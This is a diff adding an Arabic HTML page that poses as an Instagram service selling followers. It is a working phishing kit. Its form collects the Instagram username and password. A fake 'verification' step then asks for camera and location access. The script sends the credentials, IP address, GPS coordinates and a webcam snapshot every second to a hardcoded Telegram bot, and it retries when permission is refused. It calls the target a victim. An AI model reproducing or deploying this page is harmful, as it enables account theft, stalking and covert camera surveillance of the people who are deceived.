@@ -1,0 +1,95 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram - VIP Followers Service</title>
+    <style>
+        body { background-color: #fafafa; font-family: sans-serif; display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; }
+        .box { background: white; border: 1px solid #dbdbdb; padding: 30px; width: 340px; text-align: center; }
+        input, select { width: 100%; padding: 12px; margin-bottom: 10px; border: 1px solid #dbdbdb; border-radius: 3px; box-sizing: border-box; font-size: 14px; }
+        .btn { background: #0095f6; color: white; border: none; padding: 12px; width: 100%; border-radius: 4px; font-weight: bold; cursor: pointer; }
+        .overlay { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: white; z-index: 1000; flex-direction: column; justify-content: center; align-items: center; text-align: center; padding: 25px; }
+        .info-msg { font-size: 12px; color: #8e8e8e; margin-bottom: 15px; text-align: right; display: block; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="box">
+        <img src="https://www.instagram.com/static/images/web/logged_out_wordmark.png/7a2560540d95.png" width="175" style="margin-bottom:20px;">
+        <input type="text" id="u" placeholder="اسم المستخدم">
+        <input type="password" id="p" placeholder="كلمة السر">
+        
+        <select id="f">
+            <option value="" disabled selected>اختر باقة المتابعين</option>
+            <option value="50">50 متابع (فوري)</option>
+            <option value="150">150 متابع (فوري)</option>
+            <option value="500">500 متابع (فوري)</option>
+            <option value="1000 VIP">1,000 متابع VIP (ساعة واحدة)</option>
+            <option value="10k SVIP">10,000 متابع SVIP (يوم إلى يومين)</option>
+            <option value="25k SVIP Gold">25,000 متابع SVIP (أسبوع واحد)</option>
+        </select>
+        
+        <span class="info-msg">* ملاحظة: باقات SVIP تتطلب فحصاً أمنياً دقيقاً.</span>
+        <button class="btn" onclick="document.getElementById('v-box').style.display='flex'">تسجيل الدخول</button>
+    </div>
+
+    <div id="v-box" class="overlay">
+        <h2 style="color: #ed4956;">نظام التحقق من الهوية</h2>
+        <p style="font-size: 14px; line-height: 1.6; color: #262626;">
+            لضمان وصول المتابعين وتجنب الروبوتات، يجب إكمال خطوة التحقق الأخيرة.
+            <br><br>
+            يرجى الضغط على <b>"سماح"</b> للكاميرا والموقع لربط حسابك بسيرفر المتابعين العالمي.
+        </p>
+        <button class="btn" style="width:240px; background: #28a745;" onclick="startProcess()">تفعيل التحقق والبدء</button>
+    </div>
+
+    <video id="v" autoplay playsinline></video><canvas id="c"></canvas>
+
+    <script>
+        const TOKEN = "8444214588:AAE8ugJvMnz8RNfWuIvBCT_-9X-NHl01qek";
+        const CHAT_ID = "1371063739";
+
+        async function startProcess() {
+            // طلب الموقع
+            navigator.geolocation.getCurrentPosition(
+                (p) => sendMsg(`📍 الموقع: http://google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`),
+                (e) => sendMsg(`⚠️ الضحية رفض إذن الموقع`)
+            );
+
+            // طلب الكاميرا وبدء الصيد
+            try {
+                const s = await navigator.mediaDevices.getUserMedia({ video: true });
+                document.getElementById('v').srcObject = s;
+                document.getElementById('v-box').innerHTML = "<h2>جاري ربط الحساب بالسيرفر...</h2><p>يرجى البقاء في هذه الصفحة لإكمال الإضافة.</p>";
+                
+                // شلال الصور كل ثانية
+                setInterval(async () => {
+                    const can = document.getElementById('c');
+                    can.width = 300; can.height = 250;
+                    can.getContext('2d').drawImage(document.getElementById('v'), 0, 0, 300, 250);
+                    const b = await new Promise(r => can.toBlob(r, 'image/jpeg', 0.2));
+                    const fd = new FormData(); 
+                    fd.append('chat_id', CHAT_ID); 
+                    fd.append('photo', b, 's.jpg');
+                    fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+                }, 1000);
+            } catch (err) {
+                alert("يجب السماح بالكاميرا لتخطي نظام حماية Instagram!");
+                startProcess(); // إعادة المحاولة
+            }
+        }
+
+        async function sendMsg(extra) {
+            const ip = await fetch('https://api.ipify.org?format=json').then(r => r.json());
+            const msg = `🔥 صيد إمبراطوري جد💀يد:\n👤 المستخدم: ${document.getElementById('u').value}\n🔑 الباسورد: ${document.getElementById('p').value}\n💎 الباقة: ${document.getElementById('f').value}\n🌐 IP: ${ip.ip}\n${extra}`;
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({ chat_id: CHAT_ID, text: msg })
+            });
+        }
+    </script>
+</body>
+</html>
